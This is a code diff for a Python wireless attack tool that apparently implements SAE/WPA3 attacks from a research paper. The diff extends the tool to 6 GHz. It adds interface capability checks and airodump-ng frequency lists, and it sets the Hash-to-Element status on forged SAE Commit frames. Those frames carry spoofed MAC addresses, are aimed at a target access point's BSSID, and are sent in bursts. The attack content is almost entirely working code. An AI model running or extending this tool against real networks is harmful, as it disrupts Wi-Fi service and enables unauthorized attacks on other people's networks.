@@ -25,6 +25,7 @@ ATTACKS IMPLEMENTED (Paper Sections & Errata):
 ================================================================================
 """
 import os
+import re
 import sys
 import time
 import glob
@@ -435,6 +436,54 @@ def get_valid_groups(band: str) -> list:
     return valid if valid else [19]
 
 
+def check_interface_6ghz_support(interface: str) -> bool:
+    """Checks via 'iw' whether the wireless interface supports 6 GHz frequencies (>= 5955 MHz)."""
+    try:
+        result = subprocess.check_output(
+            ['iw', 'dev', interface, 'info'], stderr=subprocess.DEVNULL
+        ).decode('utf-8')
+        phy_match = re.search(r'wiphy\s+(\d+)', result)
+        if phy_match:
+            phy = f"phy{phy_match.group(1)}"
+            channels_out = subprocess.check_output(
+                ['iw', phy, 'channels'], stderr=subprocess.DEVNULL
+            ).decode('utf-8')
+            if re.search(r'5955(\.0)?\s+MHz', channels_out, re.IGNORECASE):
+                return True
+    except Exception:
+        pass
+    return False
+
+
+def get_airodump_scan_args(include_6ghz: bool = False) -> list:
+    """
+    Returns '--band abg' for standard 2.4/5 GHz scans or '-C <frequencies>'
+    including 6 GHz channels (1 to 233, step 4) as a frequency workaround.
+    """
+    if not include_6ghz:
+        return ['--band', 'abg']
+
+    freqs = []
+    # 2.4 GHz
+    for ch in range(1, 14):
+        freqs.append(str(2407 + (5 * ch)))
+    freqs.append("2484")
+
+    # 5 GHz
+    channels_5g = [
+        36, 40, 44, 48, 52, 56, 60, 64, 100, 104, 108, 112,
+        116, 120, 124, 128, 132, 136, 140, 144, 149, 153, 157, 161, 165
+    ]
+    for ch in channels_5g:
+        freqs.append(str(5000 + (5 * ch)))
+
+    # 6 GHz (Channels 1 to 233, step 4)
+    for ch in range(1, 234, 4):
+        freqs.append(str(5955 + (5 * (ch - 1))))
+
+    return ['-C', ",".join(freqs)]
+
+
 def channel_to_freq(channel: int, band: str) -> int:
     """Converts channel number and band (2.4GHz, 5GHz, 6GHz) into MHz frequency."""
     if band == "2.4GHz":
@@ -449,7 +498,7 @@ def channel_to_freq(channel: int, band: str) -> int:
 def set_channel_scientific(interface: str, channel: str, band: str = "5GHz") -> bool:
     """
     Robust channel switching supporting 2.4 GHz, 5 GHz, and 6 GHz.
-    Uses frequency-based 'iw dev <iface> set freq <MHz>' first, then falls back to phy channel.
+    Uses frequency-based 'iw dev <iface> set freq <MHz>' first, then falls back to phy channel (2.4/5 GHz only).
     """
     subprocess.run(['ip', 'link', 'set', interface, 'up'], capture_output=True)
     time.sleep(0.1)
@@ -464,20 +513,21 @@ def set_channel_scientific(interface: str, channel: str, band: str = "5GHz") -> 
             time.sleep(0.2)
             return True
 
-        # Fallback to phy channel switch for legacy drivers (2.4GHz / 5GHz)
-        info = subprocess.run(['iw', 'dev', interface, 'info'], capture_output=True, text=True, timeout=2)
-        phy_num = next(
-            (line.strip().split()[1] for line in info.stdout.splitlines() if line.strip().startswith('wiphy')),
-            None
-        )
-        if phy_num is not None:
-            res_ch = subprocess.run(
-                ['iw', 'phy', f'phy{phy_num}', 'set', 'channel', str(channel)],
-                capture_output=True, timeout=2
+        # Fallback to phy channel switch for legacy drivers (2.4GHz / 5GHz only; 6GHz requires explicit frequency)
+        if band != "6GHz":
+            info = subprocess.run(['iw', 'dev', interface, 'info'], capture_output=True, text=True, timeout=2)
+            phy_num = next(
+                (line.strip().split()[1] for line in info.stdout.splitlines() if line.strip().startswith('wiphy')),
+                None
             )
-            if res_ch.returncode == 0:
-                time.sleep(0.2)
-                return True
+            if phy_num is not None:
+                res_ch = subprocess.run(
+                    ['iw', 'phy', f'phy{phy_num}', 'set', 'channel', str(channel)],
+                    capture_output=True, timeout=2
+                )
+                if res_ch.returncode == 0:
+                    time.sleep(0.2)
+                    return True
     except Exception as e:
         logger.warning(f"[CHANNEL] Setup failed on {interface} ({band}, Ch {channel}): {e}")
     return False
@@ -577,18 +627,27 @@ def send_burst_scientific(packet_list: list, sock, interface: str, counter: Valu
     return sock
 
 
-def scanner_process(iface, interval, duration, shared, lock, b5, b2, b6=""):
-    """Continuous scanner loop that flushes memory regularly and tracks AP channel hops."""
+def scanner_process(iface, interval, duration, shared, lock, b5, b2, b6="", force_6ghz=False):
+    """Continuous scanner loop that flushes memory regularly and tracks AP channel hops across 2.4/5/6 GHz."""
     if not iface:
         return
+
+    wants_6ghz = bool(b6) or force_6ghz
+    use_6ghz = wants_6ghz and check_interface_6ghz_support(iface)
+    if wants_6ghz and not use_6ghz:
+        logger.warning(f"[SCANNER] {iface} does not report 6 GHz support; falling back to 2.4/5 GHz (--band abg).")
+    elif use_6ghz:
+        logger.info(f"[SCANNER] 6 GHz frequency scan workaround enabled on {iface}.")
+
+    scan_args = get_airodump_scan_args(include_6ghz=use_6ghz)
+
     try:
         while not SHUTDOWN_FLAG.value:
             prefix = f"/tmp/scan_cont_{int(time.time())}"
             proc = subprocess.Popen(
-                [
-                    'airodump-ng', '--write', prefix, '--output-format', 'csv',
-                    '--band', 'abg', '--write-interval', '2', iface
-                ],
+                ['airodump-ng', '--write', prefix, '--output-format', 'csv']
+                + scan_args
+                + ['--write-interval', '2', iface],
                 stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
             )
 
@@ -722,18 +781,26 @@ def run_attacker_process(
         pairs = precomputed_pairs.get(gid, [])
         return get_sae_pair_from_list(pairs, gid)
 
-    def make_commit(mac: str, seq: int = 1, gid: int = 19, s_bytes: bytes = None, f_bytes: bytes = None, pw_id: str = None):
+    # IEEE 802.11ax (6 GHz) mandates Hash-to-Element (H2E, status=126) for SAE Commit frames
+    default_sae_status = 126 if band == "6GHz" else 0
+
+    def make_commit(
+        mac: str, seq: int = 1, gid: int = 19,
+        s_bytes: bytes = None, f_bytes: bytes = None,
+        pw_id: str = None, status: int = None
+    ):
         if s_bytes is None or f_bytes is None:
             gen_s, gen_f = get_sae_pair(gid)
             if s_bytes is None:
                 s_bytes = gen_s
             if f_bytes is None:
                 f_bytes = gen_f
+        commit_status = default_sae_status if status is None else status
         payload = build_sae_payload(gid, s_bytes, f_bytes, pw_id)
         return (
             RadioTap() /
             Dot11(type=0, subtype=11, addr1=bssid, addr2=mac, addr3=bssid) /
-            Dot11Auth(algo=3, seqnum=seq, status=0) /
+            Dot11Auth(algo=3, seqnum=seq, status=commit_status) /
             payload
         )
 
@@ -1054,13 +1121,15 @@ def main():
         '6GHz': MANUAL_CHANNEL_6GHZ
     })
     lock = Lock()
+    has_6ghz_adapter = any(cfg['band'] == '6GHz' for cfg in ADAPTER_CONFIGURATION.values())
     scanner_proc = None
     if SCANNER_INTERFACE:
         scanner_proc = Process(
             target=scanner_process,
             args=(
                 SCANNER_INTERFACE, SCANNER_INTERVAL, SCANNER_DURATION,
-                shared, lock, TARGET_BSSID_5GHZ, TARGET_BSSID_2_4GHZ, TARGET_BSSID_6GHZ
+                shared, lock, TARGET_BSSID_5GHZ, TARGET_BSSID_2_4GHZ, TARGET_BSSID_6GHZ,
+                has_6ghz_adapter
             ),
             daemon=True
         )
@@ -1101,9 +1170,16 @@ def main():
                     proc_alive = False
 
                 if not proc_alive:
+                    _, _, _, target_b = get_band_dicts(band)
+                    if not target_b:
+                        logger.error(f"[CONFIG] {iface}: Target BSSID for {band} is empty. Skipping {iface}.")
+                        time.sleep(3)
+                        continue
+                    if band == "6GHz" and not check_interface_6ghz_support(iface):
+                        logger.warning(f"[HW] {iface} does not report 6 GHz channels; injection may fail.")
+
                     validate_sae_data(band)
                     log_attack_meta(attack, band, ch, iface, dry_run)
-                    _, _, _, target_b = get_band_dicts(band)
                     p = Process(
                         target=run_attacker_process,
                         args=(iface, target_b, ch, band, attack, counters[iface], shared),
